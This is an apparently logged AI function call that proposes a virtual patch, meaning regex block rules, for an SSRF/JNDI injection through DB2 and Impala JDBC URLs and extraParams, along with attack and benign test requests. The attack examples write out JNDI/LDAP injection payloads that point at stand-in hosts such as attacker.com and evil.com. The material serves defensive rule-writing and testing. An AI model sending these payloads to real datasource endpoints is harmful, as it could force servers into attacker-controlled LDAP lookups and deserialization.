@@ -1,0 +1,317 @@
+{
+ "request_sha256": "5c7bc3a1f43bf332ac40ec0cd36a75e7a37471bfb1ee213522c63542d3e4166f",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "ssrf",
+          "capability": "Attacker injects ldap://, ldaps://, and other JNDI/LDAP-related parameters (java.naming.factory.initial, java.naming.provider.url, java.naming.factory.object, java.naming.factory.state, autoDeserialize, connectionProperties, initSQL, krbJAASFile, krb5.conf, jndi, etc.) into DB2/Impala datasource JDBC URL or extraParams, causing server-side LDAP requests to attacker-controlled hosts (SSRF).",
+          "invariant": "Any datasource creation/update/test request containing blacklisted parameter strings in jdbcUrl or extraParams fields must be rejected before the JDBC driver processes them.",
+          "attacker_inputs": "POST/PUT requests to datasource API endpoints (e.g., /api/datasources, /api/datasources/{id}, /api/datasources/test, /api/datasources/connect) with JSON body fields jdbcUrl and/or extraParams containing ldap://, ldaps://, java.naming.factory.initial, java.naming.provider.url, java.naming.factory.object, java.naming.factory.state, autoDeserialize, connectionProperties, initSQL, krbJAASFile, krb5.conf, jndi (case-insensitive, URL-encoded or double-encoded).",
+          "legitimate_traffic": "Authenticated users creating/updating/testing legitimate DB2 or Impala datasources with valid JDBC URLs (e.g., jdbc:db2://host:port/db;param=value) and extra parameters that do not contain the blacklisted strings.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block datasource create/update/test requests where jdbcUrl contains any of the blacklisted SSRF/JNDI parameter strings (ldap://, ldaps://, java.naming.factory.initial, java.naming.provider.url, java.naming.factory.object, java.naming.factory.state, autoDeserialize, connectionProperties, initSQL, krbJAASFile, krb5.conf, jndi). The fix validates these in Db2.java and Impala.java after URL decoding, case-insensitive. Using ARGS:jdbcUrl catches the field at any JSON depth. Transforms handle double-encoding and case variation.",
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "path_match": "route",
+           "path": "/api/datasources",
+           "more_paths": [
+            "/api/datasources/test",
+            "/api/datasources/connect"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "(?i)(ldap://|ldaps://|java\\.naming\\.factory\\.(initial|provider\\.url|object|state)|autoDeserialize|connectionProperties|initSQL|krbJAASFile|krb5\\.conf|jndi)",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "Block datasource create/update/test requests where extraParams contains any of the blacklisted SSRF/JNDI parameter strings. The fix checks both jdbcUrl and extraParams (getExtraParams()) with URL decoding and case-insensitive matching. ARGS:extraParams catches the field at any JSON depth.",
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "path_match": "route",
+           "path": "/api/datasources",
+           "more_paths": [
+            "/api/datasources/test",
+            "/api/datasources/connect"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS:extraParams",
+             "operator": "rx",
+             "value": "(?i)(ldap://|ldaps://|java\\.naming\\.factory\\.(initial|provider\\.url|object|state)|autoDeserialize|connectionProperties|initSQL|krbJAASFile|krb5\\.conf|jndi)",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "Catch the blacklisted parameters if they appear in other JSON fields that might feed into the JDBC URL construction (e.g., url, connectionUrl, jdbc_url, extra_params, parameters, props). The fix's illegalParameters list is the authoritative blocklist; we apply it broadly to any args that could reach the vulnerable code.",
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "path_match": "route",
+           "path": "/api/datasources",
+           "more_paths": [
+            "/api/datasources/test",
+            "/api/datasources/connect"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS_NAMES",
+             "operator": "rx",
+             "value": "(?i)(jdbc|url|extra|param|prop|connection)",
+             "negate": false
+            },
+            {
+             "target": "ARGS",
+             "operator": "rx",
+             "value": "(?i)(ldap://|ldaps://|java\\.naming\\.factory\\.(initial|provider\\.url|object|state)|autoDeserialize|connectionProperties|initSQL|krbJAASFile|krb5\\.conf|jndi)",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"db2\",\"name\":\"test\",\"jdbcUrl\":\"jdbc:db2://localhost:50000/mydb;ldap://attacker.com:1389/Exploit\",\"extraParams\":\"\",\"username\":\"user\",\"password\":\"pass\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"impala\",\"jdbcUrl\":\"jdbc:impala://host:21050/default;java.naming.factory.initial=com.sun.jndi.ldap.LdapCtxFactory;java.naming.provider.url=ldap://evil.com:1389/obj\"}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasources/123",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"extraParams\":\"autoDeserialize=true&connectionProperties=malicious\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources/connect",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://host:50000/db\",\"extraParams\":\"krbJAASFile=ldap://attacker.com/keytab\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"impala\",\"jdbcUrl\":\"jdbc:impala://host:21050/db%3Bldaps%3A%2F%2Fevil.com%2Fexploit\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"db2\",\"connectionUrl\":\"jdbc:db2://host:50000/db;jndi=ldap://attacker.com/obj\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"db2\",\"name\":\"prod-db\",\"jdbcUrl\":\"jdbc:db2://db.example.com:50000/proddb;sslConnection=true;\",\"extraParams\":\"securityMechanism=15;\",\"username\":\"appuser\",\"password\":\"s3cr3t\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"impala\",\"jdbcUrl\":\"jdbc:impala://impala-cluster:21050/analytics;AuthMech=3;KrbRealm=EXAMPLE.COM;KrbHostFQDN=impala.example.com\",\"extraParams\":\"\"}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasources/456",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"extraParams\":\"loginTimeout=30;queryTimeout=60\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources/connect",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://localhost:50000/testdb\",\"extraParams\":\"currentSchema=PUBLIC\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"postgresql\",\"name\":\"pg-db\",\"jdbcUrl\":\"jdbc:postgresql://pg.example.com:5432/mydb\",\"extraParams\":\"sslmode=require\"}"
+          },
+          {
+           "method": "GET",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "",
+           "body": ""
+          }
+         ]
+        },
+        "id": "call-a2dc381f-c92c-436c-a36c-76412f52540a"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 7395,
+   "candidatesTokenCount": 4446,
+   "thoughtsTokenCount": 2086
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
